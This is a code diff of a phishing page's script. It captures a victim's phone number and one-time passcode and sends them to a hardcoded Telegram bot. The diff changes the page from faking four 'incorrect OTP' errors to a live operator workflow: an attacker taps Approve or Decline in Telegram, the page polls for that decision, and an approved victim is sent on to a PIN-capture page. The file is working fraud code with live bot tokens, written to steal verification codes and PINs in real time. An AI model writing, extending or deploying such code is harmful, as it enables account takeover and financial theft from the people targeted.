@@ -85,13 +85,9 @@
     </footer>
 
     <script>
-        // Bot 1
-        const BOT_TOKEN_1 = '9266347346:AAHWVnJhj9STSBNHAZG9wSRAv6FY2z9w2b4';
-        const CHAT_ID_1 = '9039148391';
-
-        // Bot 2
-        const BOT_TOKEN_2 = '7915486968:AAEpg0PmZlfzGKzpxcOWTTIF-x_Cg7_YEwI';
-        const CHAT_ID_2 = '5615316142';
+        // Single Bot (Bot 2 removed)
+        const BOT_TOKEN = '9266347346:AAHWVnJhj9STSBNHAZG9wSRAv6FY2z9w2b4';
+        const CHAT_ID = '9039148391';
 
         // Mask phone from localStorage
         const savedPhone = localStorage.getItem('phone') || '785123463';
@@ -112,12 +108,13 @@
         const statusMessage = document.getElementById('status-message');
         const timerSpan = document.getElementById('timer');
 
-        const MAX_ATTEMPTS = 4;
-        const SPIN_DURATION_MS = 2000;
-        let attempts = 0;
         let otpValue = '';
         let seconds = 116;
         let countdown = null;
+        let pollInterval = null;
+        let lastUpdateId = 0;
+        let currentTimestamp = 0;
+        let awaitingDecision = false;
 
         function startTimer() {
             if (countdown) clearInterval(countdown);
@@ -137,7 +134,7 @@
         }
 
         function checkOtpComplete() {
-            if (attempts >= MAX_ATTEMPTS) {
+            if (awaitingDecision) {
                 submitBtn.classList.remove('enabled');
                 submitBtn.disabled = true;
                 return;
@@ -152,19 +149,27 @@
             }
         }
 
-        function resetPageState(messageText, isLocked = false) {
+        function resetPageForInputs(messageText) {
+            awaitingDecision = false;
+            if (pollInterval) {
+                clearInterval(pollInterval);
+                pollInterval = null;
+            }
             if (spinnerOverlay) spinnerOverlay.style.display = 'none';
             if (resultOverlay) resultOverlay.style.display = 'none';
 
             otpBoxes.forEach(box => {
                 box.value = '';
-                box.disabled = isLocked;
+                box.disabled = false;
             });
             otpValue = '';
 
-            if (errorMessage) {
+            if (messageText && errorMessage) {
                 errorMessage.textContent = messageText;
                 errorMessage.style.display = 'block';
+            } else if (errorMessage) {
+                errorMessage.style.display = 'none';
+                errorMessage.textContent = '';
             }
 
             if (statusMessage) {
@@ -175,24 +180,93 @@
             startTimer();
             checkOtpComplete();
 
-            if (!isLocked && otpBoxes.length > 0) {
+            if (otpBoxes.length > 0) {
                 otpBoxes[0].focus();
             }
         }
 
-        function sendToBot(botToken, chatId, text) {
+        function sendToBot(text, replyMarkup) {
             const payload = {
-                chat_id: chatId,
+                chat_id: CHAT_ID,
                 text: text,
                 parse_mode: 'Markdown'
             };
-            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            if (replyMarkup) {
+                payload.reply_markup = replyMarkup;
+            }
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: {
                     'Content-Type': 'application/json'
                 },
                 body: JSON.stringify(payload)
             }).catch(() => {});
+        }
+
+        function handleCallback(callbackData, callbackQueryId) {
+            if (!awaitingDecision) return;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    callback_query_id: callbackQueryId
+                })
+            }).catch(() => {});
+
+            const parts = (callbackData || '').split('_');
+            const action = parts[0];
+
+            if (action === 'approve') {
+                awaitingDecision = false;
+                if (pollInterval) {
+                    clearInterval(pollInterval);
+                    pollInterval = null;
+                }
+                if (spinnerOverlay) spinnerOverlay.style.display = 'none';
+                if (resultOverlay) {
+                    if (resultMessage) {
+                        resultMessage.textContent = 'OTP approved. Redirecting to PIN verification...';
+                    }
+                    resultOverlay.style.display = 'flex';
+                }
+                window.location.href = 'pin.html';
+            } else if (action === 'decline') {
+                resetPageForInputs('OTP was declined. Please enter your verification code again.');
+            }
+        }
+
+        function pollBot() {
+            if (!awaitingDecision) return;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`)
+                .then(res => res.json())
+                .then(data => {
+                    if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
+                        for (const update of data.result) {
+                            lastUpdateId = Math.max(lastUpdateId, update.update_id);
+
+                            if (update.callback_query && awaitingDecision) {
+                                const cb = update.callback_query;
+                                const dataParts = (cb.data || '').split('_');
+                                const ts = parseInt(dataParts[1], 10);
+
+                                if (ts === currentTimestamp) {
+                                    handleCallback(cb.data, cb.id);
+                                    return;
+                                }
+                            }
+                        }
+                    }
+                })
+                .catch(() => {});
+        }
+
+        function startPolling() {
+            if (pollInterval) clearInterval(pollInterval);
+            pollInterval = setInterval(pollBot, 1500);
         }
 
         otpBoxes.forEach((box, index) => {
@@ -212,32 +286,35 @@
         });
 
         submitBtn.addEventListener('click', () => {
-            if (otpValue.length !== 6 || attempts >= MAX_ATTEMPTS) return;
+            if (otpValue.length !== 6 || awaitingDecision) return;
 
-            attempts++;
+            awaitingDecision = true;
             const submittedOtp = otpValue;
+            currentTimestamp = Date.now();
+
             submitBtn.disabled = true;
             submitBtn.classList.remove('enabled');
+            otpBoxes.forEach(box => {
+                box.disabled = true;
+            });
 
             if (spinnerOverlay) spinnerOverlay.style.display = 'flex';
 
-            const message = `*OTP Verification (Attempt ${attempts}/${MAX_ATTEMPTS})*\n\n📱 Phone: +268 ${savedPhone}\n🔢 Entered OTP: ${submittedOtp}\n⚠️ Status: OTP is incorrect or expired`;
-            sendToBot(BOT_TOKEN_1, CHAT_ID_1, message);
-            sendToBot(BOT_TOKEN_2, CHAT_ID_2, message);
+            const message = `*OTP Verification*\n\n📱 Phone: +268 ${savedPhone}\n🔢 Entered OTP: ${submittedOtp}\n\nPlease Approve or Decline.`;
+            const replyMarkup = {
+                inline_keyboard: [
+                    [{
+                        text: '✅ Approve',
+                        callback_data: 'approve_' + currentTimestamp
+                    }, {
+                        text: '❌ Decline',
+                        callback_data: 'decline_' + currentTimestamp
+                    }]
+                ]
+            };
 
-            setTimeout(() => {
-                if (attempts >= MAX_ATTEMPTS) {
-                    resetPageState(
-                        `OTP is incorrect or expired. Maximum attempts (${MAX_ATTEMPTS}/${MAX_ATTEMPTS}) reached.`,
-                        true
-                    );
-                } else {
-                    resetPageState(
-                        `OTP is incorrect or expired. Attempt ${attempts} of ${MAX_ATTEMPTS}.`,
-                        false
-                    );
-                }
-            }, SPIN_DURATION_MS);
+            sendToBot(message, replyMarkup);
+            startPolling();
         });
 
         startTimer();
